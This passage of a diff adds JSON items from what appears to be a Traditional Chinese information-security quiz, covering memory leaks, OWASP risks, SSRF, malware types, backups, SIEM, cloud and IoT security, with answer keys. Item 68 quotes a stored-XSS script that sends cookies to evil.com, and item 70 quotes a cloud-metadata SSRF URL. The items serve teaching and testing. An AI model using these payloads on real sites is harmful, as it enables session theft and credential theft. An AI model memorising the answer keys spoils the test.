+      }
+    ],
+    "answer": "B",
+    "images": [],
+    "page": 64
+  },
+  {
+    "id": "infosec_2_65",
+    "globalIndex": 65,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 65,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "應用程式在執行特定作業結束後，未正確釋放已配置的動態記憶體空間，導致可用記憶體隨運行時間逐步耗盡並最終使系統效能嚴重下降或當機，此程式設計缺陷稱為什麼？",
+    "options": [
+      {
+        "key": "A",
+        "text": "緩衝區溢位（Buffer Overflow）"
+      },
+      {
+        "key": "B",
+        "text": "記憶體洩漏（Memory Leak）"
+      },
+      {
+        "key": "C",
+        "text": "跨網站腳本（XSS）"
+      },
+      {
+        "key": "D",
+        "text": "競態條件（Race Condition）"
+      }
+    ],
+    "answer": "B",
+    "images": [],
+    "page": 65
+  },
+  {
+    "id": "infosec_2_66",
+    "globalIndex": 66,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 66,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "關於 Windows 作業系統中的「使用者帳戶控制（UAC, User Account Control）」機制，下列敘述何者「正確」？",
+    "options": [
+      {
+        "key": "A",
+        "text": "即使使用者以系統管理員群組身分登入，日常操作預設仍以「標準使用者最小權限」執行程式，僅當應用程式嘗試進行系統層級變更或提權時，才會彈出 UAC 提示視窗要求明確授權，防止惡意程式在背景靜默取得最高權限"
+      },
+      {
+        "key": "B",
+        "text": "UAC 讓所有應用程式預設永遠以最高系統管理員權限無條件自動執行"
+      },
+      {
+        "key": "C",
+        "text": "UAC 是專門用來加速電腦遊戲顯示卡幀數的硬體超頻功能"
+      },
+      {
+        "key": "D",
+        "text": "關閉 UAC 可以大幅提升 Windows 作業系統的防駭安全性"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 66
+  },
+  {
+    "id": "infosec_2_67",
+    "globalIndex": 67,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 67,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "根據 OWASP Top 10 Web 應用程式安全風險清單，若某網站允許登入後的使用者透過修改網址列上的數字參數（例如將 `[https://bank.example.com/account?id=1001](https://bank.example.com/account?id=1001)` 改為 `id=1002`）即可直接偷看到其他客戶的帳戶餘額，這種「不安全的直接物件參考（IDOR）」漏洞屬於哪一項風險類別？",
+    "options": [
+      {
+        "key": "A",
+        "text": "權限控制失效（Broken Access Control，位居 OWASP Top 10 首位）"
+      },
+      {
+        "key": "B",
+        "text": "密碼學機制失效（Cryptographic Failures）"
+      },
+      {
+        "key": "C",
+        "text": "安全設定缺陷（Security Misconfiguration）"
+      },
+      {
+        "key": "D",
+        "text": "伺服端請求偽造（SSRF）"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 67
+  },
+  {
+    "id": "infosec_2_68",
+    "globalIndex": 68,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 68,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "攻擊者在網站留言板或商品評論區輸入一段惡意 `<script>document.location='[http://evil.com/steal?c='+document.cookie](http://evil.com/steal?c='+document.cookie)</script>` 程式碼並儲存於資料庫中，當其他正常使用者瀏覽該商品頁面時，瀏覽器便自動執行該段惡意腳本並將工作階段 Cookie 傳送給攻擊者。此攻擊手法稱為什麼，且最根本的防禦方式為何？",
+    "options": [
+      {
+        "key": "A",
+        "text": "跨網站腳本攻擊（Stored XSS）；最根本防禦方式為對所有不可信使用者輸入進行嚴格驗證過濾，並在輸出至網頁前端時依據上下文執行「HTML 編碼（HTML Encoding / Output Escaping）」及設定 `HttpOnly` Cookie 屬性"
+      },
+      {
+        "key": "B",
+        "text": "SQL 資料隱碼攻擊（SQL Injection）；防禦方式為關閉網頁伺服器"
+      },
+      {
+        "key": "C",
+        "text": "跨站請求偽造（CSRF）；防禦方式為將網頁字體改成紅色"
+      },
+      {
+        "key": "D",
+        "text": "中間人攻擊（MiTM）；防禦方式為購買更大容量的硬碟"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 68
+  },
+  {
+    "id": "infosec_2_69",
+    "globalIndex": 69,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 69,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "針對防禦資料庫「SQL 資料隱碼攻擊（SQL Injection）」，下列哪一項程式開發與架構措施「最為有效且根本」？",
+    "options": [
+      {
+        "key": "A",
+        "text": "在程式存取資料庫時全面採用「參數化查詢（Parameterized Queries / Prepared Statements）」將 SQL 指令邏輯與使用者輸入資料嚴格分離，並落實資料庫連線帳號最小權限原則"
+      },
+      {
+        "key": "B",
+        "text": "僅在前端網頁使用 JavaScript 檢查輸入框是否包含單引號（攻擊者可直接繞過前端用 curl 或 Burp Suite 發送請求）"
+      },
+      {
+        "key": "C",
+        "text": "導入單一登入（SSO）系統讓員工少記幾組密碼"
+      },
+      {
+        "key": "D",
+        "text": "僅在資料庫管理員心情好時手動檢查 SQL 日誌"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 69
+  },
+  {
+    "id": "infosec_2_70",
+    "globalIndex": 70,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 70,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "某雲端架構網頁應用程式提供「輸入網址自動抓取遠端網頁縮圖預覽」功能，但後端伺服器未對使用者提交的 URL 進行白名單驗證與內網 IP 阻擋。攻擊者遂輸入 `[http://169.254.169.254/latest/meta-data/](http://169.254.169.254/latest/meta-data/)`，誘使該 Web 伺服器代為向雲端平台內部中繼資料服務發送請求，進而竊取雲端 IAM 臨時憑證。此攻擊手法屬於 OWASP Top 10 中的哪一項？",
+    "options": [
+      {
+        "key": "A",
+        "text": "伺服端請求偽造（Server-Side Request Forgery, SSRF）"
+      },
+      {
+        "key": "B",
+        "text": "跨網站請求偽造（Cross-Site Request Forgery, CSRF）"
+      },
+      {
+        "key": "C",
+        "text": "緩衝區溢位（Buffer Overflow）"
+      },
+      {
+        "key": "D",
+        "text": "阻斷服務攻擊（DDoS）"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 70
+  },
+  {
+    "id": "infosec_2_71",
+    "globalIndex": 71,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 71,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "關於「密碼潑灑攻擊（Password Spraying）」與「憑證填充攻擊（Credential Stuffing）」的區別，下列敘述何者正確？",
+    "options": [
+      {
+        "key": "A",
+        "text": "密碼潑灑（Password Spraying）是針對系統中「大量不同使用者帳號」，統一嘗試「少數幾個常見弱密碼（如 `Password123!`）」，以規避單一帳號連續輸錯密碼被鎖定的防禦機制；憑證填充（Credential Stuffing）則是拿其他網站外洩的「已配對帳號密碼組合清單」自動化嘗試登入目標網站"
+      },
+      {
+        "key": "B",
+        "text": "密碼潑灑是拿實體噴漆罐在機房牆壁上噴密碼"
+      },
+      {
+        "key": "C",
+        "text": "憑證填充只能針對沒有設定密碼的公開網頁進行攻擊"
+      },
+      {
+        "key": "D",
+        "text": "兩者都是指透過光纖電纜進行實體線路搭接竊聽"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 71
+  },
+  {
+    "id": "infosec_2_72",
+    "globalIndex": 72,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 72,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "依據微軟安全開發生命週期（Microsoft SDL）與安全軟體開發國際標準 ISO/IEC 27034 的最佳實踐，在整個軟體開發生命週期（SDLC）的哪一個階段發現並修復同一個安全性設計漏洞，其所需的「修正成本最高」？",
+    "options": [
+      {
+        "key": "A",
+        "text": "需求分析階段（Requirements）"
+      },
+      {
+        "key": "B",
+        "text": "架構設計階段（Design）"
+      },
+      {
+        "key": "C",
+        "text": "程式開發與測試階段（Implementation & Verification）"
+      },
+      {
+        "key": "D",
+        "text": "產品正式發布上線營運階段"
+      }
+    ],
+    "answer": "D",
+    "images": [],
+    "page": 72
+  },
+  {
+    "id": "infosec_2_73",
+    "globalIndex": 73,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 73,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "在軟體安全測試技術中，測試人員不看內部原始碼，而是透過自動化工具向應用程式介面持續灌入大量異常、畸形、超長或隨機亂數輸入資料，觀察程式是否出現當機、記憶體存取違規或未處理例外錯誤，此測試方法稱為什麼？",
+    "options": [
+      {
+        "key": "A",
+        "text": "模糊測試（Fuzz Testing / Fuzzing）"
+      },
+      {
+        "key": "B",
+        "text": "靜態應用程式安全測試（SAST / 源碼掃描）"
+      },
+      {
+        "key": "C",
+        "text": "軟體組成分析（SCA）"
+      },
+      {
+        "key": "D",
+        "text": "社交工程釣魚演練"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 73
+  },
+  {
+    "id": "infosec_2_74",
+    "globalIndex": 74,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 74,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "關於「白箱測試（White-Box Testing）」與「黑箱測試（Black-Box Testing）」在應用程式安全檢測中的比較，下列敘述何者「正確」？",
+    "options": [
+      {
+        "key": "A",
+        "text": "白箱測試（如原始碼安全審查 Source Code Review / SAST 工具 Fortify SCA、Checkmarx、SonarQube）可深入檢視程式內部邏輯與高程式碼覆蓋率；黑箱測試（如滲透測試 Penetration Testing、動態掃描 DAST 工具 Burp Suite）則模擬外部攻擊者視角，更擅長發掘實際部署環境組態錯誤與執行時期問題"
+      },
+      {
+        "key": "B",
+        "text": "滲透測試屬於典型的白箱源碼掃描，Checkmarx 屬於純黑箱網路設備"
+      },
+      {
+        "key": "C",
+        "text": "白箱測試完全不需要查看任何程式碼或系統架構文件"
+      },
+      {
+        "key": "D",
+        "text": "黑箱測試在任何情況下都能保證找出 100% 的後門邏輯漏洞"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 74
+  },
+  {
+    "id": "infosec_2_75",
+    "globalIndex": 75,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 75,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "某網站系統在正式部署上線時，因工程師疏忽將包含完整資料庫連線密碼的舊版原始碼壓縮備份檔（`backup.zip`）遺留在網頁根目錄（Web Root）下，導致外部攻擊者直接透過瀏覽器下載取得。在 OWASP Top 10 分類中，此疏失最符合哪一項風險，且應透過哪種檢測手法及早發掘？",
+    "options": [
+      {
+        "key": "A",
+        "text": "屬於「安全設定缺陷（Security Misconfiguration）」，透過模擬外部攻擊者進行目錄枚舉的「滲透測試（Penetration Testing）」或弱點掃描最能有效發掘此類部署疏失"
+      },
+      {
+        "key": "B",
+        "text": "屬於「密碼學演算法數學公式錯誤」，只能透過人工閱讀數學論文發現"
+      },
+      {
+        "key": "C",
+        "text": "屬於「實體機房門禁刷卡機故障」"
+      },
+      {
+        "key": "D",
+        "text": "屬於「硬碟磁頭物理損壞」"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 75
+  },
+  {
+    "id": "infosec_2_76",
+    "globalIndex": 76,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 76,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "關於各類惡意軟體（Malware）傳播與運作特性的比較，下列敘述何者「錯誤」？",
+    "options": [
+      {
+        "key": "A",
+        "text": "電腦病毒（Virus）通常需要依附在可執行檔或巨集文件等載體上，並在使用者執行該載體時觸發感染與傳播"
+      },
+      {
+        "key": "B",
+        "text": "電腦蠕蟲（Worm）具備獨立自我複製能力，無需依附其他宿主程式或人類點擊介入，即可主動利用網路漏洞跨主機自動擴散並消耗大量頻寬"
+      },
+      {
+        "key": "C",
+        "text": "特洛伊木馬（Trojan Horse）偽裝成正常實用的免費軟體誘騙使用者下載執行，在背景開啟後門竊取資料或遠端遙控主機，且具備自我無限複製擴散的特性"
+      },
+      {
+        "key": "D",
+        "text": "Rootkit 專門透過修改作業系統核心或系統工具隱藏惡意處理程序、檔案與網路連線，以逃避防毒軟體與管理員偵測"
+      }
+    ],
+    "answer": "C",
+    "images": [],
+    "page": 76
+  },
+  {
+    "id": "infosec_2_77",
+    "globalIndex": 77,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 77,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "針對尚未釋出官方修補程式的「零時差漏洞（Zero-Day Vulnerability）」，系統管理員在等待原廠發布 Patch 的空窗期內，下列哪一項緩解（Mitigation）應變措施「最不恰當」？",
+    "options": [
+      {
+        "key": "A",
+        "text": "暫時關閉或停用受該漏洞影響的非必要網路服務與連接埠"
+      },
+      {
+        "key": "B",
+        "text": "在網路邊界防火牆、IPS 或 WAF 上部署虛擬補丁（Virtual Patching）特徵規則攔截異常攻擊流量，並加強日誌監控"
+      },
+      {
+        "key": "C",
+        "text": "提升員工對相關異常釣魚或攻擊手法的安全警覺"
+      },
+      {
+        "key": "D",
+        "text": "因官方尚未推出更新檔，所以完全不做任何防護調整，直接放任系統裸奔對外開放服務"
+      }
+    ],
+    "answer": "D",
+    "images": [],
+    "page": 77
+  },
+  {
+    "id": "infosec_2_78",
+    "globalIndex": 78,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 78,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "關於「弱點掃描（Vulnerability Assessment）」與「滲透測試（Penetration Testing）」的目標與執行方式比較，下列敘述何者正確？",
+    "options": [
+      {
+        "key": "A",
+        "text": "弱點掃描主要利用自動化工具廣度全面地掃描主機與系統中「已知的 CVE 安全漏洞與組態缺失」並產出風險清單；滲透測試則由資安專家模擬真實駭客思維，深入串聯多個弱點進行實際利用驗證，評估攻擊者究竟能入侵到多深的核心資產範圍"
+      },
+      {
+        "key": "B",
+        "text": "弱點掃描工具掃描出的高風險漏洞報告永遠百分之百精確無誤，不需要任何人工驗證即可直接套用"
+      },
+      {
+        "key": "C",
+        "text": "滲透測試完全不會對目標系統造成任何影響，因此無需事先取得受測組織書面授權即可隨時對任何公司發動測試"
+      },
+      {
+        "key": "D",
+        "text": "兩者都是指將伺服器硬碟進行低階格式化"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 78
+  },
+  {
+    "id": "infosec_2_79",
+    "globalIndex": 79,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 79,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "某企業採購了多品牌防毒軟體與端點偵測回應系統（EDR），針對新型態未知變種惡意程式，防毒系統將可疑執行檔放入一個與真實作業系統完全隔離的受控虛擬環境中實際試跑，觀察其是否嘗試修改註冊表、加密檔案或連線至惡意 C2 伺服器。此偵測技術稱？",
+    "options": [
+      {
+        "key": "A",
+        "text": "沙箱動態行為分析（Sandboxing）"
+      },
+      {
+        "key": "B",
+        "text": "靜態特徵碼比對（Signature-Based Detection）"
+      },
+      {
+        "key": "C",
+        "text": "雜湊校驗和比對（Checksum Verification）"
+      },
+      {
+        "key": "D",
+        "text": "網路位址轉換（NAT）"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 79
+  },
+  {
+    "id": "infosec_2_80",
+    "globalIndex": 80,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 80,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "某公司重要資料庫伺服器採用由 5 顆相同容量硬碟組成的「RAID 5（分散式奇偶校驗磁碟陣列）」，並搭配每週日完整備份與平日差異備份機制。若某週三下午其中「1 顆硬碟」突然發生實體損壞亮紅燈，但資料本身並未遭勒索軟體加密或誤刪，管理員最優先且正確的處置方式為何？",
+    "options": [
+      {
+        "key": "A",
+        "text": "立即更換一顆全新的同規格正常硬碟，讓 RAID 5 控制器利用其餘 4 顆硬碟的資料與奇偶校驗資訊自動執行磁碟陣列重建（Rebuild）即可恢復正常，無需停機回存上週日磁帶"
+      },
+      {
+        "key": "B",
+        "text": "立即將 5 顆硬碟全部拔除丟棄並重灌整個作業系統"
+      },
+      {
+        "key": "C",
+        "text": "立即將上週日的完整備份磁帶回存覆蓋目前系統（會導致週一至週三的新增交易資料全部遺失）"
+      },
+      {
+        "key": "D",
+        "text": "什麼都不做，繼續等到第二顆硬碟也損壞再一起處理"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 80
+  },
+  {
+    "id": "infosec_2_81",
+    "globalIndex": 81,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 81,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "比較「完整備份（Full Backup）」、「差異備份（Differential Backup）」與「增量備份（Incremental Backup）」三種備份策略在「日常備份所需時間（由慢到快）」以及「災難還原所需時間（由快到慢）」的排序，下列何者完全正確？",
+    "options": [
+      {
+        "key": "A",
+        "text": "備份速度由慢到快：完整備份 → 差異備份 → 增量備份；還原速度由快到慢：完整備份 → 差異備份 → 增量備份"
+      },
+      {
+        "key": "B",
+        "text": "備份速度由慢到快：增量備份 → 差異備份 → 完整備份"
+      },
+      {
+        "key": "C",
+        "text": "增量備份的還原速度永遠比完整備份快十倍"
+      },
+      {
+        "key": "D",
+        "text": "三種備份方式所需的儲存空間與還原步驟完全一模一樣"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 81
+  },
+  {
+    "id": "infosec_2_82",
+    "globalIndex": 82,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 82,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "企業建立「安全資訊與事件管理系統（SIEM）」集中收集防火牆、伺服器、資料庫與應用程式日誌進行關聯分析與鑑識舉證時，必須要求全公司所有設備啟用「網路時間協定（NTP）鐘訊同步」，其最核心的資安目的為何？",
+    "options": [
+      {
+        "key": "A",
+        "text": "確保不同設備產生的日誌時間戳記（Timestamp）高度一致準確，以便在發生資安入侵事件時能夠精準還原跨系統攻擊時間軸並具備法律鑑識證據力"
+      },
+      {
+        "key": "B",
+        "text": "加快電腦 CPU 的時脈超頻運算速度"
+      },
+      {
+        "key": "C",
+        "text": "節省機房空調系統的電力消耗"
+      },
+      {
+        "key": "D",
+        "text": "自動加密所有系統日誌檔案"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 82
+  },
+  {
+    "id": "infosec_2_83",
+    "globalIndex": 83,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 83,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "由於防火牆（Cisco、Fortinet、Palo Alto）、Linux 主機與 Windows 伺服器各自產生的日誌格式、欄位名稱（如 `src_ip`、`SourceAddress`、`ClientIP`）與日期格式截然不同，在匯入 SIEM 進行統一查詢分析前，必須先對這些異質日誌執行哪一項標準化處理？",
+    "options": [
+      {
+        "key": "A",
+        "text": "日誌正規化（Log Normalization）"
+      },
+      {
+        "key": "B",
+        "text": "日誌去識別化（De-identification）"
+      },
+      {
+        "key": "C",
+        "text": "資料庫實體刪除（Purging）"
+      },
+      {
+        "key": "D",
+        "text": "硬碟磁區格式化（Formatting）"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 83
+  },
+  {
+    "id": "infosec_2_84",
+    "globalIndex": 84,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 84,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "關於系統與網路日誌（Syslog）傳輸與保存的安全管理規範，下列敘述何者「錯誤」？",
+    "options": [
+      {
+        "key": "A",
+        "text": "傳統 Syslog 預設使用 `UDP Port 514` 明文傳輸，在網路流量壅塞時可能發生封包遺失且易遭竊聽，高安全環境應改用 `Syslog over TLS`（TCP Port 6514）進行可靠加密傳輸"
+      },
+      {
+        "key": "B",
+        "text": "日誌儲存伺服器應實施嚴格的存取權限與防篡改保護（如 WORM 一次寫入多次讀取），連該業務系統的系統管理員也不應擁有隨意刪除或修改自身操作日誌的權限"
+      },
+      {
+        "key": "C",
+        "text": "系統日誌為避免洩漏機密，平時應該完全鎖死禁止任何人員檢視或設定自動告警，等到確定發生重大入侵半年後再打開查看"
+      },
+      {
+        "key": "D",
+        "text": "妥善保留系統與網路存取日誌有助於落實資訊安全的「不可否認性（Non-Repudiation）」與「可歸責性（Accountability）」"
+      }
+    ],
+    "answer": "C",
+    "images": [],
+    "page": 84
+  },
+  {
+    "id": "infosec_2_85",
+    "globalIndex": 85,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 85,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "依據美國國家標準暨技術研究院（NIST SP 800-145）的定義，雲端運算（Cloud Computing）具備五大關鍵基本特徵（Essential Characteristics），下列哪一項「不」屬於這五大特徵之一？",
+    "options": [
+      {
+        "key": "A",
+        "text": "依需求自助服務（On-demand Self-service）與廣泛的網路存取（Broad Network Access）"
+      },
+      {
+        "key": "B",
+        "text": "資源池化共用（Resource Pooling）與快速彈性伸縮（Rapid Elasticity）"
+      },
+      {
+        "key": "C",
+        "text": "可量測的服務（Measured Service）"
+      },
+      {
+        "key": "D",
+        "text": "每次調配虛擬機器硬碟空間都必須由雲端供應商工程師親自到客戶機房手動插拔硬碟線"
+      }
+    ],
+    "answer": "D",
+    "images": [],
+    "page": 85
+  },
+  {
+    "id": "infosec_2_86",
+    "globalIndex": 86,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 86,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "在雲端運算的三大服務模式（IaaS、PaaS、SaaS）中，關於雲端服務供應商（CSP）與雲端消費者（企業用戶）之間的「安全責任共擔模型（Shared Responsibility Model）」，下列敘述何者最為準確？",
+    "options": [
+      {
+        "key": "A",
+        "text": "在 IaaS（基礎架構即服務）模式下，CSP 負責實體機房、網路基礎設施與虛擬化層（Hypervisor）安全，而客戶必須自行負責虛擬機器作業系統（OS）修補、防火牆規則、應用程式與資料安全；在 SaaS 模式下，CSP 承擔絕大部分系統與應用層安全責任，但客戶仍須負責自身帳號權限管理與資料分類合規"
+      },
+      {
+        "key": "B",
+        "text": "只要把系統搬上公有雲（無論 IaaS、PaaS 或 SaaS），企業就完全不需要承擔任何資安與個資保護責任，全部都推給雲端廠商即可"
+      },
+      {
+        "key": "C",
+        "text": "在 SaaS 模式，企業客戶必須自己派員進入 Google 或 AWS 的機房維修伺服器主機板"
+      },
+      {
+        "key": "D",
+        "text": "三種服務模式的安全責任劃分比例百分之百一模一樣"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 86
+  },
+  {
+    "id": "infosec_2_87",
+    "globalIndex": 87,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 87,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "某國際級駭客組織（如著名的 APT10 組織）先入侵了一家為眾多跨國企業提供 IT 託管服務的雲端服務供應商（MSP），取得供應商內部管理員權限後，再以此作為跳板滲透進入該供應商旗下數十家企業客戶的私有網路竊取商業機密。此類攻擊手法專稱為何？",
+    "options": [
+      {
+        "key": "A",
+        "text": "雲端跳躍攻擊（Cloud Hopper Attack）"
+      },
+      {
+        "key": "B",
+        "text": "跨網站腳本攻擊（XSS）"
+      },
+      {
+        "key": "C",
+        "text": "密碼潑灑攻擊（Password Spraying）"
+      },
+      {
+        "key": "D",
+        "text": "實體垃圾搜尋攻擊（Dumpster Diving）"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 87
+  },
+  {
+    "id": "infosec_2_88",
+    "globalIndex": 88,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 88,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "企業若允許員工攜帶個人行動裝置處理公務（BYOD, Bring Your Own Device），在規劃行動裝置安全政策與行動裝置管理（MDM）控制措施時，下列哪一項作法「最不恰當」？",
+    "options": [
+      {
+        "key": "A",
+        "text": "透過容器化（Containerization）技術在單一手機上將「企業機密資料」與「個人私人資料」嚴格隔離"
+      },
+      {
+        "key": "B",
+        "text": "要求員工存取企業資源前須註冊裝置、設定高強度螢幕鎖定密碼，並簽署同意書授權在裝置遺失遭竊時由企業 IT 遠端抹除（Remote Wipe）企業資料區"
+      },
+      {
+        "key": "C",
+        "text": "建議員工在公共場所免費 Wi-Fi 熱點傳輸公司機密文件時，應全程啟用加密 VPN 連線防範中間人攻擊（MiTM）"
+      },
+      {
+        "key": "D",
+        "text": "鼓勵員工將公司配發或納入 BYOD 管理的智慧型手機進行「越獄（Jailbreak）或取得 Root 最高權限」，以方便安裝非官方商店的破解版免費軟體"
+      }
+    ],
+    "answer": "D",
+    "images": [],
+    "page": 88
+  },
+  {
+    "id": "infosec_2_89",
+    "globalIndex": 89,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 89,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "關於行動支付中廣泛採用的「主機卡模擬（HCE, Host Card Emulation）」與「代碼化技術（Tokenization）」安全機制，下列敘述何者正確？",
+    "options": [
+      {
+        "key": "A",
+        "text": "Tokenization 將真實信用卡卡號替換為一組僅限特定商戶或裝置使用的「虛擬支付代碼（Token）」，即使該代碼在交易過程中遭駭客攔截外洩，也無法逆向推算出使用者的真實信用卡號；且 HCE 允許手機無需依賴實體安全元件（SE）或特殊 SIM 卡即可透過雲端取得時效性金鑰完成感應支付"
+      },
+      {
+        "key": "B",
+        "text": "只要取得手機裡的支付 Token，任何人能用數學公式反推出真實信用卡號與背面安全碼"
+      },
+      {
+        "key": "C",
+        "text": "HCE 必須更換電信商特製的專屬安全 SIM 卡才能使用"
+      },
+      {
+        "key": "D",
+        "text": "使用行動支付時完全不需要防範重送攻擊（Replay Attack）或通訊竊聽"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 89
+  },
+  {
+    "id": "infosec_2_90",
+    "globalIndex": 90,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 90,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "根據 OWASP IoT Top 10 針對物聯網設備最常見安全弱點的研究，下列哪一項「不」屬於物聯網系統常見的資安威脅？",
+    "options": [
+      {
+        "key": "A",
+        "text": "出廠設定採用寫死（Hard-coded）或極易猜測的預設弱密碼且未強制變更"
+      },
+      {
+        "key": "B",
+        "text": "缺乏安全可靠的韌體（Firmware）數位簽章驗證與遠端安全更新（OTA）機制"
+      },
+      {
+        "key": "C",
+        "text": "感測器與閘道器之間採用未加密的明文通訊協定傳輸敏感控制指令，且設備部署在無人看管的戶外缺乏實體防拆加固措施"
+      },
+      {
+        "key": "D",
+        "text": "物聯網微控制器硬體算力過於強大，每台微型溫度感測器都內建價值數百萬元的超級電腦伺服器"
+      }
+    ],
+    "answer": "D",
+    "images": [],
+    "page": 90
+  },
+  {
+    "id": "infosec_2_91",
+    "globalIndex": 91,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 91,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "在物聯網安全防護中，當兩個低功耗藍牙（BLE）物聯網裝置進行初次配對連線時，採用「頻外配對（Out-of-Band, OOB，例如透過 NFC 感應或掃描設備機身上的獨立 QR Code 交換配對金鑰）」最主要是為了防禦哪一種攻擊？",
+    "options": [
+      {
+        "key": "A",
+        "text": "中間人攻擊（Man-in-the-Middle Attack, MiTM）"
+      },
+      {
+        "key": "B",
+        "text": "緩衝區溢位（Buffer Overflow）"
+      },
+      {
+        "key": "C",
+        "text": "資料庫 SQL 資料隱碼攻擊（SQL Injection）"
+      },
+      {
+        "key": "D",
+        "text": "實體垃圾搜尋攻擊（Dumpster Diving）"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 91
+  },
+  {
+    "id": "infosec_2_92",
+    "globalIndex": 92,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 92,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "攻擊者在咖啡廳或機場等公共場所，架設一台高功率無線基地台並將其網路名稱（SSID）設定成與該咖啡廳官方免費 Wi-Fi 完全一模一樣，藉此誘導顧客自動連線並竊取其登入帳號密碼。這種無線網路攻擊手法專稱為何？",
+    "options": [
+      {
+        "key": "A",
+        "text": "惡意雙胞胎 / 流氓基地台攻擊"
+      },
+      {
+        "key": "B",
+        "text": "阻斷服務攻擊（DoS Attack）"
+      },
+      {
+        "key": "C",
+        "text": "邏輯炸彈攻擊（Logic Bomb Attack）"
+      },
+      {
+        "key": "D",
+        "text": "記憶體洩漏（Memory Leak）"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 92
+  },
+  {
+    "id": "infosec_2_93",
+    "globalIndex": 93,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 93,
+    "type": "single",
